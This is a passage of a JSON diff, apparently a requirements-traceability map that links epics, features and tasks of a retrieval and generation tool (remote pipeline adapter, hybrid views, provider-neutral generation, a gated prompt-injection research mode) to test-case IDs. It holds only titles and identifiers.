+      }
+    },
+    "EP-13": {
+      "title": "Remote Retrieval Pipeline Adapter",
+      "testCaseCount": 61,
+      "features": {
+        "FT-13.01": {
+          "title": "Adapter contract extensions for remote pipelines",
+          "testCases": [
+            "TC-RMT-001",
+            "TC-RMT-002",
+            "TC-RMT-003"
+          ],
+          "tasks": {
+            "TK-13.01.01": [
+              "TC-RMT-001",
+              "TC-RMT-002"
+            ],
+            "TK-13.01.02": [
+              "TC-RMT-001",
+              "TC-RMT-003"
+            ],
+            "TK-13.01.03": [
+              "TC-RMT-003"
+            ],
+            "TK-13.01.04": [
+              "TC-RMT-001",
+              "TC-RMT-002"
+            ]
+          }
+        },
+        "FT-13.02": {
+          "title": "Stage provenance and inspection payload schema version 2",
+          "testCases": [
+            "TC-RMT-004",
+            "TC-RMT-005",
+            "TC-RMT-006",
+            "TC-RMT-007",
+            "TC-RMT-008",
+            "TC-RMT-009"
+          ],
+          "tasks": {
+            "TK-13.02.01": [
+              "TC-RMT-004"
+            ],
+            "TK-13.02.02": [
+              "TC-RMT-004",
+              "TC-RMT-005"
+            ],
+            "TK-13.02.03": [
+              "TC-RMT-006"
+            ],
+            "TK-13.02.04": [
+              "TC-RMT-007",
+              "TC-RMT-008",
+              "TC-RMT-009"
+            ],
+            "TK-13.02.05": [
+              "TC-RMT-009"
+            ],
+            "TK-13.02.06": [
+              "TC-RMT-004",
+              "TC-RMT-005",
+              "TC-RMT-007",
+              "TC-RMT-008",
+              "TC-RMT-009"
+            ]
+          }
+        },
+        "FT-13.03": {
+          "title": "Fused score normalisation and shared packer",
+          "testCases": [
+            "TC-RMT-010",
+            "TC-RMT-011",
+            "TC-RMT-012",
+            "TC-RMT-013",
+            "TC-RMT-014",
+            "TC-RMT-015"
+          ],
+          "tasks": {
+            "TK-13.03.01": [
+              "TC-RMT-010",
+              "TC-RMT-012"
+            ],
+            "TK-13.03.02": [
+              "TC-RMT-013"
+            ],
+            "TK-13.03.03": [
+              "TC-RMT-015"
+            ],
+            "TK-13.03.04": [
+              "TC-RMT-010",
+              "TC-RMT-011",
+              "TC-RMT-012",
+              "TC-RMT-013",
+              "TC-RMT-014",
+              "TC-RMT-015"
+            ]
+          }
+        },
+        "FT-13.04": {
+          "title": "Configuration, token from the environment and masking",
+          "testCases": [
+            "TC-RMT-016",
+            "TC-RMT-017",
+            "TC-RMT-018",
+            "TC-RMT-019",
+            "TC-RMT-020",
+            "TC-RMT-021"
+          ],
+          "tasks": {
+            "TK-13.04.01": [
+              "TC-RMT-016",
+              "TC-RMT-017",
+              "TC-RMT-021"
+            ],
+            "TK-13.04.02": [
+              "TC-RMT-016",
+              "TC-RMT-018"
+            ],
+            "TK-13.04.03": [
+              "TC-RMT-019",
+              "TC-RMT-020"
+            ],
+            "TK-13.04.04": [
+              "TC-RMT-020",
+              "TC-RMT-021"
+            ]
+          }
+        },
+        "FT-13.05": {
+          "title": "Outbound request policy: guarded fetch and endpoint classes",
+          "testCases": [
+            "TC-RMT-022",
+            "TC-RMT-023",
+            "TC-RMT-024",
+            "TC-RMT-025",
+            "TC-RMT-026",
+            "TC-RMT-027",
+            "TC-RMT-028",
+            "TC-RMT-029",
+            "TC-RMT-030"
+          ],
+          "tasks": {
+            "TK-13.05.01": [
+              "TC-RMT-022",
+              "TC-RMT-023"
+            ],
+            "TK-13.05.02": [
+              "TC-RMT-024",
+              "TC-RMT-025",
+              "TC-RMT-028"
+            ],
+            "TK-13.05.03": [
+              "TC-RMT-026",
+              "TC-RMT-027"
+            ],
+            "TK-13.05.04": [
+              "TC-RMT-029"
+            ],
+            "TK-13.05.05": [
+              "TC-RMT-030"
+            ],
+            "TK-13.05.06": [
+              "TC-RMT-022",
+              "TC-RMT-023",
+              "TC-RMT-024",
+              "TC-RMT-027",
+              "TC-RMT-029",
+              "TC-RMT-030"
+            ]
+          }
+        },
+        "FT-13.06": {
+          "title": "RemotePipelineAdapter and the JALINGO v1 profile",
+          "testCases": [
+            "TC-RMT-031",
+            "TC-RMT-032",
+            "TC-RMT-033",
+            "TC-RMT-034",
+            "TC-RMT-035",
+            "TC-RMT-036",
+            "TC-RMT-037",
+            "TC-RMT-038",
+            "TC-RMT-039"
+          ],
+          "tasks": {
+            "TK-13.06.01": [
+              "TC-RMT-031"
+            ],
+            "TK-13.06.02": [
+              "TC-RMT-032",
+              "TC-RMT-033",
+              "TC-RMT-036"
+            ],
+            "TK-13.06.03": [
+              "TC-RMT-031",
+              "TC-RMT-032"
+            ],
+            "TK-13.06.04": [
+              "TC-RMT-033",
+              "TC-RMT-034",
+              "TC-RMT-035",
+              "TC-RMT-036",
+              "TC-RMT-038",
+              "TC-RMT-039"
+            ],
+            "TK-13.06.05": [
+              "TC-RMT-037",
+              "TC-RMT-045"
+            ],
+            "TK-13.06.06": [
+              "TC-RMT-031",
+              "TC-RMT-033",
+              "TC-RMT-034",
+              "TC-RMT-035",
+              "TC-RMT-037",
+              "TC-RMT-039"
+            ]
+          }
+        },
+        "FT-13.07": {
+          "title": "Pipeline integration: no embedding, budget pass-through, content egress rule and trace id",
+          "testCases": [
+            "TC-RMT-040",
+            "TC-RMT-041",
+            "TC-RMT-042",
+            "TC-RMT-043",
+            "TC-RMT-044",
+            "TC-RMT-045",
+            "TC-RMT-046"
+          ],
+          "tasks": {
+            "TK-13.07.01": [
+              "TC-RMT-040"
+            ],
+            "TK-13.07.02": [
+              "TC-RMT-041",
+              "TC-RMT-043"
+            ],
+            "TK-13.07.03": [
+              "TC-RMT-042",
+              "TC-RMT-043"
+            ],
+            "TK-13.07.04": [
+              "TC-RMT-044"
+            ],
+            "TK-13.07.05": [
+              "TC-RMT-046"
+            ],
+            "TK-13.07.06": [
+              "TC-RMT-040",
+              "TC-RMT-041",
+              "TC-RMT-042",
+              "TC-RMT-045",
+              "TC-RMT-046"
+            ]
+          }
+        },
+        "FT-13.08": {
+          "title": "Fake remote pipeline server and recorded fixtures",
+          "testCases": [
+            "TC-RMT-047",
+            "TC-RMT-048",
+            "TC-RMT-049",
+            "TC-RMT-050",
+            "TC-RMT-051",
+            "TC-RMT-052"
+          ],
+          "tasks": {
+            "TK-13.08.01": [
+              "TC-RMT-047",
+              "TC-RMT-048"
+            ],
+            "TK-13.08.02": [
+              "TC-RMT-047",
+              "TC-RMT-050",
+              "TC-RMT-052"
+            ],
+            "TK-13.08.03": [
+              "TC-RMT-049",
+              "TC-RMT-051"
+            ],
+            "TK-13.08.04": [
+              "TC-RMT-047",
+              "TC-RMT-048",
+              "TC-RMT-049"
+            ],
+            "TK-13.08.05": [
+              "TC-RMT-051",
+              "TC-RMT-052"
+            ]
+          }
+        },
+        "FT-13.09": {
+          "title": "Contract-suite conformance by selection rule",
+          "testCases": [
+            "TC-RMT-053",
+            "TC-RMT-054",
+            "TC-RMT-055",
+            "TC-RMT-056",
+            "TC-RMT-057"
+          ],
+          "tasks": {
+            "TK-13.09.01": [
+              "TC-RMT-053",
+              "TC-RMT-057"
+            ],
+            "TK-13.09.02": [
+              "TC-RMT-054",
+              "TC-RMT-055",
+              "TC-RMT-056"
+            ],
+            "TK-13.09.03": [
+              "TC-RMT-053",
+              "TC-RMT-056",
+              "TC-RMT-057"
+            ]
+          }
+        },
+        "FT-13.10": {
+          "title": "Inbound request hardening",
+          "testCases": [
+            "TC-RMT-058",
+            "TC-RMT-059"
+          ],
+          "tasks": {
+            "TK-13.10.01": [
+              "TC-RMT-058",
+              "TC-RMT-059"
+            ],
+            "TK-13.10.02": [
+              "TC-RMT-058",
+              "TC-RMT-059"
+            ]
+          }
+        },
+        "FT-13.11": {
+          "title": "Documentation and live verification",
+          "testCases": [
+            "TC-RMT-060",
+            "TC-RMT-061"
+          ],
+          "tasks": {
+            "TK-13.11.01": [
+              "TC-RMT-060"
+            ],
+            "TK-13.11.02": [
+              "TC-RMT-060"
+            ],
+            "TK-13.11.03": [
+              "TC-RMT-061"
+            ]
+          }
+        }
+      }
+    },
+    "EP-14": {
+      "title": "Hybrid and Multi-Stage Retrieval Views",
+      "testCaseCount": 30,
+      "features": {
+        "FT-14.01": {
+          "title": "Budget slider, re-pack preview and packing meter",
+          "testCases": [
+            "TC-HYB-001",
+            "TC-HYB-002",
+            "TC-HYB-003",
+            "TC-HYB-004",
+            "TC-HYB-005",
+            "TC-HYB-006",
+            "TC-HYB-007"
+          ],
+          "tasks": {
+            "TK-14.01.01": [
+              "TC-HYB-001"
+            ],
+            "TK-14.01.02": [
+              "TC-HYB-002",
+              "TC-HYB-003",
+              "TC-HYB-007",
+              "TC-HYB-027"
+            ],
+            "TK-14.01.03": [
+              "TC-HYB-004"
+            ],
+            "TK-14.01.04": [
+              "TC-HYB-005",
+              "TC-HYB-006"
+            ],
+            "TK-14.01.05": [
+              "TC-HYB-001"
+            ],
+            "TK-14.01.06": [
+              "TC-HYB-002",
+              "TC-HYB-004",
+              "TC-HYB-005",
+              "TC-HYB-007"
+            ]
+          }
+        },
+        "FT-14.02": {
+          "title": "Chunk provenance, score labelling and stage table",
+          "testCases": [
+            "TC-HYB-008",
+            "TC-HYB-009",
+            "TC-HYB-010",
+            "TC-HYB-011",
+            "TC-HYB-012",
+            "TC-HYB-013"
+          ],
+          "tasks": {
+            "TK-14.02.01": [
+              "TC-HYB-009",
+              "TC-HYB-010",
+              "TC-HYB-013"
+            ],
+            "TK-14.02.02": [
+              "TC-HYB-008"
+            ],
+            "TK-14.02.03": [
+              "TC-HYB-011",
+              "TC-HYB-013",
+              "TC-HYB-028"
+            ],
+            "TK-14.02.04": [
+              "TC-HYB-012",
+              "TC-HYB-027"
+            ],
+            "TK-14.02.05": [
+              "TC-HYB-009",
+              "TC-HYB-011",
+              "TC-HYB-012",
+              "TC-HYB-013"
+            ]
+          }
+        },
+        "FT-14.03": {
+          "title": "Query bar, histogram and panels under budget selection",
+          "testCases": [
+            "TC-HYB-014",
+            "TC-HYB-015",
+            "TC-HYB-016"
+          ],
+          "tasks": {
+            "TK-14.03.01": [
+              "TC-HYB-014"
+            ],
+            "TK-14.03.02": [
+              "TC-HYB-015"
+            ],
+            "TK-14.03.03": [
+              "TC-HYB-014",
+              "TC-HYB-015",
+              "TC-HYB-016"
+            ]
+          }
+        },
+        "FT-14.04": {
+          "title": "Compare across budgets and across adapters",
+          "testCases": [
+            "TC-HYB-017",
+            "TC-HYB-018",
+            "TC-HYB-019",
+            "TC-HYB-020"
+          ],
+          "tasks": {
+            "TK-14.04.01": [
+              "TC-HYB-017"
+            ],
+            "TK-14.04.02": [
+              "TC-HYB-018"
+            ],
+            "TK-14.04.03": [
+              "TC-HYB-017",
+              "TC-HYB-019",
+              "TC-HYB-020"
+            ],
+            "TK-14.04.04": [
+              "TC-HYB-017",
+              "TC-HYB-018",
+              "TC-HYB-019",
+              "TC-HYB-020"
+            ]
+          }
+        },
+        "FT-14.05": {
+          "title": "Accessibility of the hybrid views",
+          "testCases": [
+            "TC-HYB-021",
+            "TC-HYB-022",
+            "TC-HYB-023",
+            "TC-HYB-024",
+            "TC-HYB-025",
+            "TC-HYB-026"
+          ],
+          "tasks": {
+            "TK-14.05.01": [
+              "TC-HYB-026"
+            ],
+            "TK-14.05.02": [
+              "TC-HYB-021",
+              "TC-HYB-023",
+              "TC-HYB-024",
+              "TC-HYB-025",
+              "TC-HYB-026"
+            ],
+            "TK-14.05.03": [
+              "TC-HYB-021",
+              "TC-HYB-022",
+              "TC-HYB-024"
+            ]
+          }
+        },
+        "FT-14.06": {
+          "title": "Golden journeys and performance for hybrid views",
+          "testCases": [
+            "TC-HYB-027",
+            "TC-HYB-028",
+            "TC-HYB-029",
+            "TC-HYB-030"
+          ],
+          "tasks": {
+            "TK-14.06.01": [
+              "TC-HYB-027"
+            ],
+            "TK-14.06.02": [
+              "TC-HYB-028"
+            ],
+            "TK-14.06.03": [
+              "TC-HYB-029",
+              "TC-HYB-030"
+            ]
+          }
+        }
+      }
+    },
+    "EP-15": {
+      "title": "Provider-neutral generation",
+      "testCaseCount": 31,
+      "features": {
+        "FT-15.01": {
+          "title": "Generation provider abstraction",
+          "testCases": [
+            "TC-LGN-001",
+            "TC-LGN-002",
+            "TC-LGN-003"
+          ],
+          "tasks": {
+            "TK-15.01.01": [
+              "TC-LGN-001"
+            ],
+            "TK-15.01.02": [
+              "TC-LGN-002"
+            ],
+            "TK-15.01.03": [
+              "TC-LGN-003",
+              "TC-LGN-024"
+            ],
+            "TK-15.01.04": []
+          }
+        },
+        "FT-15.02": {
+          "title": "OpenAI-compatible Chat Completions provider",
+          "testCases": [
+            "TC-LGN-004",
+            "TC-LGN-005",
+            "TC-LGN-006",
+            "TC-LGN-007",
+            "TC-LGN-008",
+            "TC-LGN-009",
+            "TC-LGN-010"
+          ],
+          "tasks": {
+            "TK-15.02.01": [
+              "TC-LGN-004"
+            ],
+            "TK-15.02.02": [
+              "TC-LGN-005"
+            ],
+            "TK-15.02.03": [
+              "TC-LGN-006"
+            ],
+            "TK-15.02.04": [
+              "TC-LGN-007"
+            ],
+            "TK-15.02.05": [
+              "TC-LGN-008",
+              "TC-LGN-009"
+            ],
+            "TK-15.02.06": [
+              "TC-LGN-010"
+            ],
+            "TK-15.02.07": []
+          }
+        },
+        "FT-15.03": {
+          "title": "Prompt fidelity for Chat Completions",
+          "testCases": [
+            "TC-LGN-011",
+            "TC-LGN-012"
+          ],
+          "tasks": {
+            "TK-15.03.01": [
+              "TC-LGN-011"
+            ],
+            "TK-15.03.02": [
+              "TC-LGN-012"
+            ]
+          }
+        },
+        "FT-15.04": {
+          "title": "Token counts from one source and context headroom",
+          "testCases": [
+            "TC-LGN-013",
+            "TC-LGN-014",
+            "TC-LGN-015",
+            "TC-LGN-016"
+          ],
+          "tasks": {
+            "TK-15.04.01": [
+              "TC-LGN-013"
+            ],
+            "TK-15.04.02": [
+              "TC-LGN-014"
+            ],
+            "TK-15.04.03": [
+              "TC-LGN-015"
+            ],
+            "TK-15.04.04": [
+              "TC-LGN-016"
+            ]
+          }
+        },
+        "FT-15.05": {
+          "title": "Attribution via the configured provider",
+          "testCases": [
+            "TC-LGN-017",
+            "TC-LGN-018",
+            "TC-LGN-019"
+          ],
+          "tasks": {
+            "TK-15.05.01": [
+              "TC-LGN-017"
+            ],
+            "TK-15.05.02": [
+              "TC-LGN-018"
+            ],
+            "TK-15.05.03": [
+              "TC-LGN-019"
+            ],
+            "TK-15.05.04": [
+              "TC-LGN-017"
+            ]
+          }
+        },
+        "FT-15.06": {
+          "title": "Local-only mode",
+          "testCases": [
+            "TC-LGN-020",
+            "TC-LGN-021",
+            "TC-LGN-022",
+            "TC-LGN-023",
+            "TC-LGN-024"
+          ],
+          "tasks": {
+            "TK-15.06.01": [
+              "TC-LGN-023"
+            ],
+            "TK-15.06.02": [
+              "TC-LGN-020",
+              "TC-LGN-021",
+              "TC-LGN-023",
+              "TC-LGN-024"
+            ],
+            "TK-15.06.03": [
+              "TC-LGN-022"
+            ],
+            "TK-15.06.04": []
+          }
+        },
+        "FT-15.07": {
+          "title": "Compare: two providers, same prompt",
+          "testCases": [
+            "TC-LGN-025",
+            "TC-LGN-026"
+          ],
+          "tasks": {
+            "TK-15.07.01": [
+              "TC-LGN-025"
+            ],
+            "TK-15.07.02": [
+              "TC-LGN-026"
+            ]
+          }
+        },
+        "FT-15.08": {
+          "title": "Fake OpenAI-compatible server fixture",
+          "testCases": [
+            "TC-LGN-027",
+            "TC-LGN-028"
+          ],
+          "tasks": {
+            "TK-15.08.01": [
+              "TC-LGN-027",
+              "TC-LGN-028"
+            ],
+            "TK-15.08.02": [
+              "TC-LGN-028",
+              "TC-LGN-030"
+            ]
+          }
+        },
+        "FT-15.09": {
+          "title": "Accessibility, golden journey and live check for local generation",
+          "testCases": [
+            "TC-LGN-029",
+            "TC-LGN-030",
+            "TC-LGN-031"
+          ],
+          "tasks": {
+            "TK-15.09.01": [
+              "TC-LGN-029"
+            ],
+            "TK-15.09.02": [
+              "TC-LGN-030"
+            ],
+            "TK-15.09.03": [
+              "TC-LGN-031"
+            ]
+          }
+        }
+      }
+    },
+    "EP-16": {
+      "title": "Research mode: injection planting and reporting",
+      "testCaseCount": 26,
+      "features": {
+        "FT-16.01": {
+          "title": "Research gating and safety preflight",
+          "testCases": [
+            "TC-ATK-001",
+            "TC-ATK-002",
+            "TC-ATK-003",
+            "TC-ATK-004",
+            "TC-ATK-005"
+          ],
+          "tasks": {
+            "TK-16.01.01": [
+              "TC-ATK-001"
+            ],
+            "TK-16.01.02": [
+              "TC-ATK-002"
+            ],
+            "TK-16.01.03": [
+              "TC-ATK-003",
+              "TC-ATK-005"
+            ],
+            "TK-16.01.04": [
+              "TC-ATK-004"
+            ],
+            "TK-16.01.05": []
+          }
+        },
+        "FT-16.02": {
+          "title": "Payload and canary planting",
+          "testCases": [
+            "TC-ATK-006",
+            "TC-ATK-007",
+            "TC-ATK-008",
+            "TC-ATK-009",
+            "TC-ATK-010",
+            "TC-ATK-011"
+          ],
+          "tasks": {
+            "TK-16.02.01": [
+              "TC-ATK-006",
+              "TC-ATK-007"
+            ],
+            "TK-16.02.02": [
+              "TC-ATK-008"
+            ],
+            "TK-16.02.03": [
+              "TC-ATK-009"
+            ],
+            "TK-16.02.04": [
+              "TC-ATK-010"
+            ],
+            "TK-16.02.05": [
+              "TC-ATK-011"
+            ]
+          }
+        },
+        "FT-16.03": {
+          "title": "Per-run observation and inert renderer",
+          "testCases": [
+            "TC-ATK-012",
+            "TC-ATK-013",
+            "TC-ATK-014",
+            "TC-ATK-015",
+            "TC-ATK-016",
+            "TC-ATK-017",
+            "TC-ATK-018"
+          ],
+          "tasks": {
+            "TK-16.03.01": [
+              "TC-ATK-012"
+            ],
+            "TK-16.03.02": [
+              "TC-ATK-013"
+            ],
+            "TK-16.03.03": [
+              "TC-ATK-014",
+              "TC-ATK-015"
+            ],
+            "TK-16.03.04": [
+              "TC-ATK-016"
+            ],
+            "TK-16.03.05": [
+              "TC-ATK-016",
+              "TC-ATK-017"
+            ],
+            "TK-16.03.06": [
+              "TC-ATK-018"
+            ]
+          }
+        },
+        "FT-16.04": {
+          "title": "Batch runs, metrics and export",
+          "testCases": [
+            "TC-ATK-019",
+            "TC-ATK-020",
+            "TC-ATK-021",
+            "TC-ATK-022",
+            "TC-ATK-023",
+            "TC-ATK-024",
+            "TC-ATK-025",
+            "TC-ATK-026"
+          ],
+          "tasks": {
+            "TK-16.04.01": [
+              "TC-ATK-019",
+              "TC-ATK-020"
+            ],
+            "TK-16.04.02": [
+              "TC-ATK-021"
+            ],
+            "TK-16.04.03": [
+              "TC-ATK-022"
+            ],
+            "TK-16.04.04": [
+              "TC-ATK-023",
+              "TC-ATK-026"
+            ],
+            "TK-16.04.05": [
+              "TC-ATK-024",
+              "TC-ATK-025"
             ]
           }
         }
